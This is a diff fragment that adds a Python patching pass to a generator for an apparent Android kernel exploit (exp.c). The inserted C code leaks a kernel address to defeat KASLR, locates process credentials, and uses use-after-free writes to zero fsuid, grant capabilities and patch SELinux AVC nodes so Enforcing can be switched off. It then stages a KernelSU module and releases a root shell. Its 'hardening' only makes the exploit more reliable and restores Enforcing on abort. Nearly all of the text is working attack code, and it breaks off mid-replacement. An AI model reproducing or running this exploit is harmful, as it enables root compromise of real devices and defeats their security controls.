@@ -5932,6 +5932,1639 @@ out:
     kp_src = kp_src.replace(_old, _new)
     open(kp2, "w").write(kp_src)
 
+    # --- precision / panic-safety hardening pass --------------------------
+    # The generated tree is still the source of truth for builds; this pass
+    # collapses every UAF store onto the trace-verified helper, adds hard
+    # KASLR/module gates, restores Enforcing on every child exit, and makes
+    # AVC fail closed with immediate rollback.  Every transform is asserted
+    # and logs each high-risk stage so a log proves what was actually done.
+    def _hr(text, old, new, tag):
+        n = text.count(old)
+        if n != 1:
+            raise SystemExit(
+                "hardening: %s expected 1 occurrence, got %d" % (tag, n))
+        return text.replace(old, new)
+
+    def _hslice(text, start, end, new, tag):
+        if text.count(start) != 1:
+            raise SystemExit(
+                "hardening: %s start count=%d" % (tag, text.count(start)))
+        i = text.index(start)
+        j = text.index(end, i)
+        return text[:i] + new + text[j:]
+
+    ep = os.path.join(DST, "exp.c")
+    e = open(ep).read()
+
+    # Restore Enforcing from every exit path in the privileged child.  The
+    # parent is unprivileged, so the child must close its own window even on
+    # parent abort (Q), go.flag timeout and command-pipe EOF.
+    _anchor = "\n/*\n * The reclaimed 2k input_dev carries its own vals pointer in the spray"
+    _restore_helper = r'''
+static int child_restore_enforcing(const char *where) {
+    int before = selinux_enforce_now();
+    int fd, werr = 0, after;
+
+    if (before == 1) {
+        printf("[enforce] child restore (%s): already Enforcing=1\n", where);
+        return 0;
+    }
+    fd = open("/sys/fs/selinux/enforce",
+              O_WRONLY | O_NOFOLLOW | O_CLOEXEC);
+    if (fd < 0) {
+        werr = errno;
+    } else {
+        if (write(fd, "1", 1) != 1)
+            werr = errno ? errno : EIO;
+        if (close(fd) != 0 && werr == 0)
+            werr = errno;
+    }
+    after = selinux_enforce_now();
+    printf("[enforce] child restore (%s): before=%d write_errno=%d after=%d\n",
+           where, before, werr, after);
+    return after == 1 ? 0 : -1;
+}
+'''
+    e = _hr(e, _anchor, _restore_helper + _anchor, "child restore helper")
+
+    _old = '''    /* Restore Enforcing: with KSU disabled the reference's post-finit_module
+     * restore never runs.  fsuid is 0 and the AVC node is permissive, so the
+     * owner-DAC open and the security:setenforce check stay allowed. */
+    {
+        int ef = open("/sys/fs/selinux/enforce", O_WRONLY);
+
+        if (ef < 0) {
+            printf("[-] restore enforce open errno=%d\\n", errno);
+        } else {
+            if (write(ef, "1", 1) != 1)
+                printf("[-] restore enforce write errno=%d\\n", errno);
+            close(ef);
+        }
+        if (selinux_enforce_now() != 1)
+            printf("[-] enforce still not 1 after restore\\n");
+    }
+'''
+    _new = '''    /* Restore Enforcing before serving; never leave the window open. */
+    if (child_restore_enforcing("child_final_stage") != 0)
+        fprintf(stderr, "[-] child_final_stage: enforce restore failed\\n");
+'''
+    e = _hr(e, _old, _new, "final stage restore")
+
+    e = _hr(e,
+'''            if (!got_flag) {
+                fprintf(stderr, "[-] child: go.flag timeout\\n");
+                _exit(4);
+            }''',
+'''            if (!got_flag) {
+                fprintf(stderr, "[-] child: go.flag timeout\\n");
+                (void)child_restore_enforcing("go.flag timeout");
+                _exit(4);
+            }''', "go.flag timeout restore")
+    e = _hr(e,
+'''        } else if (c == 'Q') {
+            _exit(0);
+        }''',
+'''        } else if (c == 'Q') {
+            (void)child_restore_enforcing("parent Q abort");
+            _exit(0);
+        }''', "Q restore")
+    e = _hr(e,
+'''        if (n == 0)
+            _exit(2);  /* parent closed the command pipe */''',
+'''        if (n == 0) {
+            (void)child_restore_enforcing("command pipe EOF");
+            _exit(2);  /* parent closed the command pipe */
+        }''', "pipe EOF restore")
+    e = _hr(e,
+'''            _exit(2);
+        }
+        ids[0] = (uint32_t)getuid();''',
+'''            (void)child_restore_enforcing("command pipe read error");
+            _exit(2);
+        }
+        ids[0] = (uint32_t)getuid();''', "pipe error restore")
+
+    # Parent abort helper + KASLR hard validation, inserted before main().
+    _anchor = "int main(int argc, char **argv) {"
+    _helpers = r'''
+static void parent_try_restore_enforcing(const char *where) {
+    int before = selinux_enforce_now();
+    int fd, werr = 0, after;
+
+    if (before == 1) {
+        printf("[enforce] parent restore check (%s): already Enforcing=1\n",
+               where);
+        return;
+    }
+    fd = open("/sys/fs/selinux/enforce",
+              O_WRONLY | O_NOFOLLOW | O_CLOEXEC);
+    if (fd < 0) {
+        werr = errno;
+    } else {
+        if (write(fd, "1", 1) != 1)
+            werr = errno ? errno : EIO;
+        if (close(fd) != 0 && werr == 0)
+            werr = errno;
+    }
+    after = selinux_enforce_now();
+    printf("[enforce] parent restore (%s): before=%d write_errno=%d after=%d\n",
+           where, before, werr, after);
+}
+
+static void stop_child_and_restore(pid_t child, int go, const char *why) {
+    int status = 0, reaped = 0;
+
+    fprintf(stderr, "[-] abort: %s; stopping child and restoring Enforcing\n",
+            why);
+    if (go >= 0) {
+        char q = 'Q';
+
+        if (write(go, &q, 1) != 1)
+            fprintf(stderr, "[!] abort: child Q write errno=%d\n", errno);
+    }
+    if (child > 0) {
+        for (int w = 0; w < 100; w++) {
+            pid_t r = waitpid(child, &status, WNOHANG);
+
+            if (r == child) {
+                reaped = 1;
+                printf("[abort] child exited status=%#x\n", status);
+                break;
+            }
+            if (r < 0 && errno != EINTR)
+                break;
+            usleep(20000);
+        }
+        if (!reaped)
+            fprintf(stderr,
+                    "[!] abort: child did not exit after Q; not using SIGKILL "
+                    "while the Permissive window may be open\n");
+    }
+    if (go >= 0)
+        close(go);
+    parent_try_restore_enforcing(why);
+    printf("[abort] final enforce=%d\n", selinux_enforce_now());
+}
+
+static int kaslr_validate_word(unsigned long long worker,
+                               unsigned long long *slide_out,
+                               const char *where) {
+    const unsigned long long low21 = 0x1fffffULL;
+    unsigned long long slide = worker - SYM_UHID_WORKER;
+    int canonical = ((worker >> 48) == 0xffffULL);
+    int low_match = ((worker & low21) == (SYM_UHID_WORKER & low21));
+    int slide_align = ((slide & low21) == 0);
+    int slide_range = (slide <= 0x40000000ULL);
+
+    printf("[kaslr] %s worker=%#llx canonical=%d low21=%#llx expected=%#llx "
+           "low_match=%d slide=%#llx align2m=%d range=%d\n",
+           where, worker, canonical, worker & low21,
+           SYM_UHID_WORKER & low21, low_match, slide, slide_align,
+           slide_range);
+    if (!canonical || !low_match || !slide_align || !slide_range) {
+        fprintf(stderr, "[-] kaslr: %s rejected worker=%#llx slide=%#llx\n",
+                where, worker, slide);
+        return -1;
+    }
+    *slide_out = slide;
+    return 0;
+}
+
+static int kaslr_leak_checked(unsigned long long *worker_out,
+                              unsigned long long *slide_out,
+                              const char *where) {
+    for (int a = 0; a < 4; a++) {
+        unsigned llo = 0, lhi = 0, llo2 = 0, lhi2 = 0;
+        unsigned long long w, w2, s;
+
+        if (a)
+            usleep(200000);
+        if (leak_word(2288, &llo) != 0 || leak_word(2289, &lhi) != 0) {
+            fprintf(stderr, "[-] kaslr: %s attempt=%d read failed\n",
+                    where, a + 1);
+            continue;
+        }
+        w = ((unsigned long long)lhi << 32) | llo;
+        if (kaslr_validate_word(w, &s, where) != 0)
+            continue;
+        if (leak_word(2288, &llo2) != 0 || leak_word(2289, &lhi2) != 0) {
+            fprintf(stderr, "[-] kaslr: %s attempt=%d verify read failed\n",
+                    where, a + 1);
+            continue;
+        }
+        w2 = ((unsigned long long)lhi2 << 32) | llo2;
+        if (w2 != w) {
+            fprintf(stderr, "[-] kaslr: %s attempt=%d inconsistent reads "
+                    "first=%#llx second=%#llx\n", where, a + 1, w, w2);
+            continue;
+        }
+        printf("[+] kaslr: %s accepted worker=%#llx slide=%#llx "
+               "(two identical reads + 2MiB/canonical/range checks)\n",
+               where, w, s);
+        *worker_out = w;
+        *slide_out = s;
+        return 0;
+    }
+    fprintf(stderr, "[-] KASLR leak/validation failed (%s)\n", where);
+    return -1;
+}
+
+'''
+    e = _hr(e, _anchor, _helpers + _anchor, "parent/kaslr helpers")
+
+    # Leak-only mode: replace its weak 12-bit check with the shared gate.
+    e = _hr(e,
+'''        int lcpu = 0;
+        unsigned llo = 0, lhi = 0;
+        int lok = 0;
+''',
+'''        int lcpu = 0;
+''', "leak mode vars")
+    _old_loop_start = "        for (int a = 0; a < 4 && !lok; a++) {"
+    _old_loop_end = "    }\n    /* diting: tracefs trigger smoke test. */"
+    _new_loop = '''        unsigned long long worker = 0, slide = 0;
+
+        if (kaslr_leak_checked(&worker, &slide, "leak") != 0)
+            return 1;
+        printf("[+] stage leak done: worker.func=%#llx slide=%#llx\\n",
+               worker, slide);
+        return 0;
+'''
+    e = _hslice(e, _old_loop_start, _old_loop_end, _new_loop, "leak mode body")
+
+    # Full path KASLR stage.
+    _new_kaslr = '''    printf("[*] === stage 1/9: KASLR leak + validation ===\\n");
+    unsigned long long worker = 0, slide = 0;
+
+    if (kaslr_leak_checked(&worker, &slide, "full") != 0)
+        return 1;
+    printf("[+] stage 1/9 done: worker.func=%#llx slide=%#llx\\n",
+           worker, slide);
+#ifndef DITING_NO_KSU
+    printf("[*] === stage 1b/9: module pre-patch gate ===\\n");
+    setenv("KSUD_MODE", ksud_mode ? "late-load" : "finit_module", 1);
+    if (ksu_preprepare_module(slide, syms) != 0) {
+        fprintf(stderr, "[-] stage 1b/9 FAILED: module pre-patch failed; "
+                        "aborting before any kernel write\\n");
+        return 1;
+    }
+    printf("[+] stage 1b/9 done: module pre-patch ready (MISSING=0)\\n");
+#endif
+
+'''
+    e = _hslice(e,
+        "    /* 1. KASLR: worker.func low/high through the wacom OOB read. */",
+        "    /* 2. Trace window: ", _new_kaslr, "full kaslr")
+
+    # Trace/spray stage logs and completion proof.
+    e = _hslice(e,
+        "    /* 2. Trace window: ",
+        "    unsigned char *raw = malloc(TRACE_BUF_BYTES);",
+        '''    /* 2. Trace window + spray setup. */
+    printf("[*] === stage 2/9: trace + spray setup ===\\n");
+    if (trace_prepare() != 0) {
+        fprintf(stderr, "[-] stage 2/9 FAILED: trace prepare failed\\n");
+        return 1;
+    }
+    printf("[+] stage 2/9a done: trace events armed\\n");
+    if (spray_setup() < 0) {
+        fprintf(stderr, "[-] stage 2/9 FAILED: spray setup failed\\n");
+        return 1;
+    }
+    printf("[+] stage 2/9 done: spray setup ready\\n");
+
+''', "stage2")
+
+    # Cred discovery logs.
+    e = _hr(e,
+        "    /* 3. Spawn the wait child and capture its exec cred.",
+        '    printf("[*] === stage 3/9: cred discovery + trace capture ===\\n");\n'
+        "    /* 3. Spawn the wait child and capture its exec cred.",
+        "stage3 start")
+    e = _hr(e,
+        '    printf("[+] child %d cred = %#llx (direct vals path)\\n", (int)child, R);',
+        '    printf("[+] stage 3/9 done: child %d cred = %#llx (direct vals path)\\n",\n'
+        '           (int)child, R);',
+        "stage3 done")
+
+    # Cred oracle: accept only trace-confirmed cred->lsm-blob pairs.
+    _old_cred = "    /* 4. Locate the live cred with a userspace oracle:"
+    _new_cred = '''    /* 4. Locate the live cred with a userspace oracle.  Only creds that
+     *    appeared as the first half of a verified cred->lsm-blob pair are
+     *    eligible; unpaired trace pointers are rejected instead of guessed. */
+    printf("[*] === stage 4/9: cred oracle (confirmed pairs only) ===\\n");
+    unsigned long long cand[12], live = 0;
+    int nc = 0, rejected_unpaired = 0;
+
+    for (int k = 0; k < g_npairs && nc < 12; k++) {
+        unsigned long long p = g_pair_cred[k];
+        int dup = 0;
+
+        if (!p || (p >> 48) != 0xffffULL || (p & 7ULL)) {
+            rejected_unpaired++;
+            continue;
+        }
+        for (int j = 0; j < nc; j++)
+            if (cand[j] == p)
+                dup = 1;
+        if (!dup)
+            cand[nc++] = p;
+    }
+    rejected_unpaired += g_tr_npts;
+    if (!nc && R && (R >> 48) == 0xffffULL && !(R & 7ULL))
+        cand[nc++] = R;
+    printf("[*] cred: pairs=%d accepted=%d rejected_unpaired=%d\\n",
+           g_npairs, nc, rejected_unpaired);
+    if (!nc) {
+        fprintf(stderr, "[-] no trace-confirmed cred candidate\\n");
+        stop_child_and_restore(child, go, "no confirmed cred candidate");
+        return 1;
+    }
+    printf("[*] probing %d cred candidates (first=%#llx)\\n", nc, cand[0]);
+    for (int k = 0; k < nc; k++)
+        printf("[*] cand[%d]=%#llx\\n", k, cand[k]);
+'''
+    e = _hslice(e, _old_cred,
+                "    for (int k = 0; k < nc && !live; k++) {",
+                _new_cred, "cred candidates")
+    e = _hr(e,
+'''    if (!live) {
+        fprintf(stderr, "[-] no live cred among %d candidates\\n", nc);
+        return 1;
+    }''',
+'''    if (!live) {
+        fprintf(stderr, "[-] no live cred among %d candidates\\n", nc);
+        stop_child_and_restore(child, go, "no live cred");
+        return 1;
+    }''', "no live cred abort")
+    e = _hr(e,
+        '    printf("[+] live cred %#llx via euid oracle\\n", R);',
+        '    printf("[+] stage 4/9 done: live cred %#llx via euid oracle\\n", R);',
+        "stage4 done")
+
+    # Capability stage logs and safe abort.
+    e = _hr(e,
+        "    /* 5. Capabilities: two overlapping stores pin the bits finit_module",
+        '    printf("[*] === stage 5/9: capability patch ===\\n");\n'
+        "    /* 5. Capabilities: two overlapping stores pin the bits finit_module",
+        "stage5 start")
+    e = _hr(e,
+'''    if (!caps_ok) {
+        fprintf(stderr, "[-] caps incomplete (eff=%#llx bnd=%#llx)\\n",
+                (unsigned long long)caps[0], (unsigned long long)caps[1]);
+        if (go >= 0) {
+            char q = 'Q';
+
+            (void)!write(go, &q, 1);
+        }
+        _exit(1);
+    }''',
+'''    if (!caps_ok) {
+        fprintf(stderr, "[-] stage 5/9 FAILED: caps incomplete "
+                "(eff=%#llx bnd=%#llx)\\n",
+                (unsigned long long)caps[0], (unsigned long long)caps[1]);
+        stop_child_and_restore(child, go, "capabilities incomplete");
+        return 1;
+    }
+    printf("[+] stage 5/9 done: caps verified eff=%#llx bnd=%#llx\\n",
+           (unsigned long long)caps[0], (unsigned long long)caps[1]);''',
+        "caps failure")
+
+    # KSU config stage logs and safe abort.
+    e = _hr(e,
+        "    /* 6. Hand the KSU stage its slide and symbol path; the command pipe",
+        '    printf("[*] === stage 6/9: KSU config handoff ===\\n");\n'
+        "    /* 6. Hand the KSU stage its slide and symbol path; the command pipe",
+        "stage6 start")
+    e = _hr(e,
+'''        if (cfg_bad) {
+            if (go >= 0) {
+                char q = 'Q';
+
+                (void)!write(go, &q, 1);
+            }
+            _exit(1);
+        }''',
+'''        if (cfg_bad) {
+            stop_child_and_restore(child, go, "ksu.cfg write failed");
+            return 1;
+        }
+        printf("[+] stage 6/9 done: ksu.cfg written\\n");''',
+        "cfg failure")
+
+    # AVC parent block: hard guards, no stale avc_pending, rollback every
+    # patched node in every mode, and fail-closed abort with Enforcing restore.
+    _new_avc = r'''    int avc_ok = 0;
+    int avc_fatal = 0;
+    long avc_t0_ms = now_ms();
+    int avc_rounds_done = 0;
+    uint64_t avc_used[128];
+    int avc_used_n = 0;
+
+    printf("[*] === stage 7/9: AVC grant + fsuid zero ===\n");
+    if (avc_direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0) {
+        fprintf(stderr, "[-] stage 7/9 FAILED: fsuid zero write failed\n");
+        stop_child_and_restore(child, go, "fsuid zero write failed");
+        return 1;
+    }
+    spray_drain();
+    printf("[+] stage 7/9a done: fsuid/fsgid zeroed\n");
+    if (attempts < 1)
+        attempts = 4;
+    else if (attempts > 16)
+        attempts = 16;
+    int avc_max_rounds = (avc_sched_n > 0) ? avc_sched_n : (int)attempts;
+    if (avc_max_rounds < 1)
+        avc_max_rounds = 4;
+    else if (avc_max_rounds > 16)
+        avc_max_rounds = 16;
+    if (avc_sched_n > 0)
+        printf("[*] avc: max_rounds=%d (hybrid schedule) "
+               "avc_tries=%ld (0=auto)\n",
+               avc_max_rounds, avc_tries);
+    else
+        printf("[*] avc: max_rounds=%d (avc_rounds=%ld) "
+               "avc_tries=%ld (0=auto)\n",
+               avc_max_rounds, attempts, avc_tries);
+    for (int round = 0;
+         round < avc_max_rounds && !avc_ok && !avc_fatal; round++) {
+        struct {
+            uint64_t cand[8];
+            uint32_t ncand;
+            uint32_t open_ok;
+            uint32_t oerr;
+            uint32_t fsuid;
+            uint32_t pre_enf;
+            uint32_t post_enf;
+            uint32_t probe_ok;
+        } rb;
+        uint32_t enf = 0xffffffffu;
+        uint64_t active[8];
+        int patched[8] = {0};
+        int active_n = 0, rep_n = 0;
+        int b_done = 0, b_rc = 0;   /* 0=have candidates, 1=skip, 2=stop */
+        int wfail = 0;
+        int hybrid = avc_sched_n > 0;
+
+        avc_rounds_done++;
+        memset(&rb, 0, sizeof(rb));
+        avc_proof_reset("round start");
+        printf("[avc] round %d/%d: trigger B\n", round + 1,
+               avc_max_rounds);
+        if (write(go, "B", 1) != 1 ||
+            read_full(st, &rb, sizeof(rb)) != 0) {
+            fprintf(stderr, "[-] avc: child B trigger/response failed\n");
+            b_rc = 2;
+        } else {
+            printf("[*] avc: round %d pre=%u open=%u errno=%u fsuid=%u "
+                   "post=%d probe=%u candidates=%u", round + 1,
+                   rb.pre_enf, rb.open_ok, rb.oerr, rb.fsuid,
+                   (int)rb.post_enf, rb.probe_ok, rb.ncand);
+            for (unsigned k = 0; k < rb.ncand && k < 8; k++)
+                printf(" %#llx", (unsigned long long)rb.cand[k]);
+            printf("\n");
+            if (rb.pre_enf != 1) {
+                printf("[-] avc: enforce was not 1 before trigger "
+                       "(pre=%u post=%d); refusing to patch\n",
+                       rb.pre_enf, (int)rb.post_enf);
+                b_rc = 2;
+            } else if (!rb.open_ok) {
+                if (avc_direct_uaf_write_syn(R + 0x1c, spray_n,
+                                             spread_ms) < 0)
+                    fprintf(stderr, "[-] avc: fsuid UAF write failed\n");
+                spray_drain();
+                b_rc = 1;
+            } else if (!rb.probe_ok) {
+                printf("[-] avc: kprobe verification unavailable or trace "
+                       "unverified; refusing to patch\n");
+                b_rc = 2;
+            } else if (rb.post_enf != 1) {
+                printf("[-] avc: setenforce write was not denied "
+                       "(pre=%u post=%u); refusing to patch\n",
+                       rb.pre_enf, rb.post_enf);
+                b_rc = 2;
+            } else if (!rb.ncand || !rb.cand[0]) {
+                printf("[-] avc: no candidate node\n");
+                b_rc = 2;
+            } else {
+                int pn = avc_proof_set(rb.cand,
+                                       (int)(rb.ncand > 8 ? 8 : rb.ncand),
+                                       "round_b");
+
+                if (pn <= 0) {
+                    fprintf(stderr, "[-] avc: no fresh validated /trace node "
+                            "proof (ret=%d); refusing to patch\n", pn);
+                    b_rc = 2;
+                } else {
+                    b_done = 1;
+                }
+            }
+        }
+        if (b_rc == 1)
+            continue;
+        if (b_rc == 2 || !b_done)
+            break;
+        rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
+        if (hybrid) {
+            for (int k = 0; k < rep_n; k++) {
+                uint64_t p = rb.cand[k];
+                int seen = 0;
+
+                if (!p)
+                    continue;
+                if (!avc_candidate_proven(p)) {
+                    printf("[-] avc: reject unproven candidate %#llx\n",
+                           (unsigned long long)p);
+                    continue;
+                }
+                for (int u = 0; u < avc_used_n; u++)
+                    if (avc_used[u] == p) {
+                        seen = 1;
+                        break;
+                    }
+                if (seen) {
+                    printf("[*] avc: skip previously used candidate %#llx\n",
+                           (unsigned long long)p);
+                    continue;
+                }
+                active[active_n++] = p;
+                if (avc_used_n < 128)
+                    avc_used[avc_used_n++] = p;
+            }
+            if (!active_n) {
+                printf("[-] avc: no fresh candidate node for hybrid round\n");
+                break;
+            }
+            printf("[*] avc: hybrid fresh candidates=%d/%d\n",
+                   active_n, rep_n);
+        } else {
+            for (int k = 0; k < rep_n; k++) {
+                if (!rb.cand[k])
+                    continue;
+                if (!avc_candidate_proven(rb.cand[k])) {
+                    printf("[-] avc: reject unproven candidate %#llx\n",
+                           (unsigned long long)rb.cand[k]);
+                    continue;
+                }
+                active[active_n++] = rb.cand[k];
+            }
+            if (!active_n) {
+                printf("[-] avc: no usable candidate node\n");
+                break;
+            }
+        }
+        {
+            int cur_mode = avc_mode;
+            int cur_delay = patch_delay_ms;
+
+            if (avc_sched_n > 0) {
+                int idx = (round < avc_sched_n) ? round : (avc_sched_n - 1);
+
+                cur_mode = avc_sched[idx].mode;
+                if (avc_sched[idx].delay_ms >= 0)
+                    cur_delay = avc_sched[idx].delay_ms;
+            }
+            if (cur_delay < 0)
+                cur_delay = 0;
+            if (cur_delay > 500)
+                cur_delay = 500;
+            printf("[avc] round=%d mode=%s candidates=%d delay=%dms "
+                   "hybrid=%d\n", round + 1, avc_mode_name(cur_mode),
+                   active_n, cur_delay, hybrid);
+            if (cur_mode == 0) {
+                int ci = active_n - 1 - (round % active_n);
+                int tries = (avc_tries > 0)
+                    ? (int)avc_tries : (hybrid ? 1 : 4);
+
+                for (int t = 0; t < tries && !avc_ok; t++) {
+                    if (avc_candidate_guard(active[ci], "patch") != 0 ||
+                        avc_direct_uaf_write(active[ci] + 28, spray_n,
+                                             spread_ms) < 0) {
+                        fprintf(stderr, "[-] avc: guarded UAF write failed\n");
+                        wfail = 1;
+                        break;
+                    }
+                    patched[ci] = 1;
+                    printf("[avc] patch OK node=%#llx off=0x1c mode=%s "
+                           "try=%d\n", (unsigned long long)active[ci],
+                           avc_mode_name(cur_mode), t + 1);
+                    spray_drain();
+                    sleep_ms_exact(cur_delay);
+                    if (write(go, "R", 1) != 1 ||
+                        read_full(st, &enf, sizeof(enf)) != 0) {
+                        fprintf(stderr, "[-] avc: R trigger/response failed\n");
+                        break;
+                    }
+                    if (tries > 1) {
+                        printf("[timing] avc round=%d mode=%s delay=%d "
+                               "elapsed=%ldms try=%d enf=%u cand=%d\n",
+                               round + 1, avc_mode_name(cur_mode), cur_delay,
+                               now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
+                        printf("[*] avc: newest-cand[%d] try %d enforce=%u\n",
+                               ci, t + 1, enf);
+                    } else {
+                        printf("[timing] avc round=%d mode=%s delay=%d "
+                               "elapsed=%ldms enf=%u cand=%d\n",
+                               round + 1, avc_mode_name(cur_mode), cur_delay,
+                               now_ms() - g_uaf_trigger_ts_ms, enf, ci);
+                        printf("[*] avc: newest-cand[%d] enforce=%u\n",
+                               ci, enf);
+                    }
+                    if (enf == 0)
+                        avc_ok = 1;
+                }
+            } else if (cur_mode == 1) {
+                for (int ci = 0; ci < active_n; ci++) {
+                    if (avc_candidate_guard(active[ci], "patch") != 0 ||
+                        avc_direct_uaf_write(active[ci] + 28, spray_n,
+                                             spread_ms) < 0) {
+                        fprintf(stderr, "[-] avc: guarded UAF write failed\n");
+                        wfail = 1;
+                        break;
+                    }
+                    patched[ci] = 1;
+                    printf("[avc] patch OK node=%#llx off=0x1c mode=allcand\n",
+                           (unsigned long long)active[ci]);
+                    spray_drain();
+                }
+                if (!wfail) {
+                    sleep_ms_exact(cur_delay);
+                    if (write(go, "R", 1) != 1 ||
+                        read_full(st, &enf, sizeof(enf)) != 0) {
+                        fprintf(stderr, "[-] avc: R trigger/response failed\n");
+                    } else {
+                        printf("[timing] avc round=%d mode=%s delay=%d "
+                               "elapsed=%ldms try=1 enf=%u\n",
+                               round + 1, avc_mode_name(cur_mode), cur_delay,
+                               now_ms() - g_uaf_trigger_ts_ms, enf);
+                        printf("[*] avc: allcand(%d) sweep enforce=%u\n",
+                               active_n, enf);
+                        if (enf == 0)
+                            avc_ok = 1;
+                    }
+                }
+            } else if (cur_mode == 2) {
+                int tries = (avc_tries > 0)
+                    ? (int)avc_tries : (hybrid ? 1 : 2);
+                int ci0 = active_n - 1;
+
+                for (int k = 0; k < active_n && !avc_ok && !wfail; k++) {
+                    int ci = (ci0 - k + active_n) % active_n;
+
+                    for (int t = 0; t < tries && !avc_ok; t++) {
+                        if (avc_candidate_guard(active[ci], "patch") != 0 ||
+                            avc_direct_uaf_write(active[ci] + 28, spray_n,
+                                                 spread_ms) < 0) {
+                            fprintf(stderr,
+                                    "[-] avc: guarded UAF write failed\n");
+                            wfail = 1;
+                            break;
+                        }
+                        patched[ci] = 1;
+                        printf("[avc] patch OK node=%#llx off=0x1c "
+                               "mode=percan try=%d\n",
+                               (unsigned long long)active[ci], t + 1);
+                        spray_drain();
+                        sleep_ms_exact(cur_delay);
+                        if (write(go, "R", 1) != 1 ||
+                            read_full(st, &enf, sizeof(enf)) != 0) {
+                            fprintf(stderr,
+                                    "[-] avc: R trigger/response failed\n");
+                            break;
+                        }
+                        if (tries > 1) {
+                            printf("[timing] avc round=%d mode=%s delay=%d "
+                                   "elapsed=%ldms try=%d enf=%u cand=%d\n",
+                                   round + 1, avc_mode_name(cur_mode),
+                                   cur_delay,
+                                   now_ms() - g_uaf_trigger_ts_ms,
+                                   t + 1, enf, ci);
+                            printf("[*] avc: percan[%d] try %d enforce=%u\n",
+                                   ci, t + 1, enf);
+                        } else {
+                            printf("[timing] avc round=%d mode=%s delay=%d "
+                                   "elapsed=%ldms enf=%u cand=%d\n",
+                                   round + 1, avc_mode_name(cur_mode),
+                                   cur_delay,
+                                   now_ms() - g_uaf_trigger_ts_ms, enf, ci);
+                            printf("[*] avc: percan[%d] enforce=%u\n",
+                                   ci, enf);
+                        }
+                        if (enf == 0)
+                            avc_ok = 1;
+                    }
+                }
+            } else {
+                int ci = 0;
+
+                if (avc_candidate_guard(active[ci], "patch") != 0 ||
+                    avc_direct_uaf_write(active[ci] + 28, spray_n,
+                                         spread_ms) < 0) {
+                    fprintf(stderr, "[-] avc: guarded UAF write failed\n");
+                    wfail = 1;
+                } else {
+                    patched[ci] = 1;
+                    printf("[avc] patch OK node=%#llx off=0x1c mode=classic\n",
+                           (unsigned long long)active[ci]);
+                    spray_drain();
+                    sleep_ms_exact(cur_delay);
+                    if (write(go, "R", 1) != 1 ||
+                        read_full(st, &enf, sizeof(enf)) != 0) {
+                        fprintf(stderr, "[-] avc: R trigger/response failed\n");
+                    } else {
+                        printf("[timing] avc round=%d mode=%s delay=%d "
+                               "elapsed=%ldms try=1 enf=%u cand=%d\n",
+                               round + 1, avc_mode_name(cur_mode), cur_delay,
+                               now_ms() - g_uaf_trigger_ts_ms, enf, ci);
+                        printf("[*] avc: classic[%d] enforce=%u\n", ci, enf);
+                        if (enf == 0)
+                            avc_ok = 1;
+                    }
+                }
+            }
+            if (avc_ok)
+                break;
+            {
+                int inv_ok = 0, inv_need = 0, inv_fail = 0;
+
+                for (int k = 0; k < active_n; k++)
+                    if (patched[k])
+                        inv_need++;
+                printf("[avc] round=%d failed; rollback patched=%d\n",
+                       round + 1, inv_need);
+                for (int k = 0; k < active_n; k++) {
+                    if (!patched[k])
+                        continue;
+                    if (avc_candidate_guard(active[k], "invalidate") != 0 ||
+                        avc_direct_uaf_write_syn(active[k], spray_n,
+                                                 spread_ms) < 0) {
+                        fprintf(stderr, "[-] avc: candidate key invalidate "
+                                "failed node=%#llx; continuing rollback\n",
+                                (unsigned long long)active[k]);
+                        inv_fail = 1;
+                        continue;
+                    }
+                    spray_drain();
+                    inv_ok++;
+                    printf("[avc] invalidated node=%#llx key fields\n",
+                           (unsigned long long)active[k]);
+                }
+                printf("[avc] rollback invalidated %d/%d patched node(s)\n",
+                       inv_ok, inv_need);
+                if (inv_fail || wfail) {
+                    avc_fatal = 1;
+                    break;
+                }
+            }
+        }
+    }
+    printf("[timing] avc total=%ldms rounds=%d result=%s\n",
+           now_ms() - avc_t0_ms, avc_rounds_done,
+           avc_ok ? "ok" : "fail");
+    if (!avc_ok) {
+        fprintf(stderr, "[-] stage 7/9 FAILED: setenforce grant failed\n");
+        stop_child_and_restore(child, go, "AVC setenforce grant failed");
+        return 1;
+    }
+    printf("[+] stage 7/9 done: shell setenforce granted\n");
+'''
+    e = _hslice(e, "    int avc_ok = 0;\n    long avc_t0_ms = now_ms();",
+                "\n    /* 8. Release the child:", _new_avc, "avc parent block")
+
+    # Release stage: create go.flag before X and never SIGKILL the child.
+    _new_release = r'''    printf("[*] === stage 8/9: release child ===\n");
+    {
+        int gg = open("/data/local/tmp/go.flag",
+                      O_CREAT | O_EXCL | O_WRONLY | O_NOFOLLOW | O_CLOEXEC,
+                      0644);
+        int gerr = 0;
+
+        if (gg < 0)
+            gerr = errno;
+        else {
+            if (write(gg, "1", 1) != 1)
+                gerr = errno ? errno : EIO;
+            if (close(gg) != 0 && gerr == 0)
+                gerr = errno;
+        }
+        if (gerr) {
+            fprintf(stderr, "[-] cannot create go.flag errno=%d\n", gerr);
+            stop_child_and_restore(child, go, "go.flag create failed");
+            return 1;
+        }
+    }
+    printf("[+] stage 8/9a done: go.flag written\n");
+    if (write(go, "X", 1) != 1) {
+        fprintf(stderr, "[-] cannot release child errno=%d\n", errno);
+        stop_child_and_restore(child, go, "child release write failed");
+        return 1;
+    }
+    printf("[+] stage 8/9 done: child released\n");
+'''
+    e = _hslice(e, '    printf("[*] releasing child (flag-gated)\\n");',
+                "\n    /* 9. Wait (bounded) for the child's final shell proof",
+                _new_release, "stage8 release")
+
+    e = _hr(e,
+        "    /* 9. Wait (bounded) for the child's final shell proof to land.",
+        '    printf("[*] === stage 9/9: wait for child final proof ===\\n");\n'
+        "    /* 9. Wait (bounded) for the child's final shell proof to land.",
+        "stage9 start")
+    e = _hr(e,
+        "    spray_release();\n    if (final_stage_ok)",
+        '    spray_release();\n'
+        '    parent_try_restore_enforcing("final");\n'
+        '    {\n'
+        '        int enf_final = selinux_enforce_now();\n\n'
+        '        if (enf_final != 1) {\n'
+        '            fprintf(stderr, "[-] final enforce=%d != 1; failing run\\n",\n'
+        '                    enf_final);\n'
+        '            final_stage_ok = 0;\n'
+        '        }\n'
+        '    }\n'
+        '    printf("[*] === audit complete: final_stage_ok=%d enforce=%d ===\\n",\n'
+        '           final_stage_ok, selinux_enforce_now());\n'
+        "    if (final_stage_ok)",
+        "final restore/log")
+
+    # AVC helpers: canonical/aligned pointer gate, fresh trace revalidation.
+    e = _hr(e,
+'''#define AVC_MAX_CAND 8
+
+static int trace_avc_ptrs(''',
+'''#define AVC_MAX_CAND 8
+
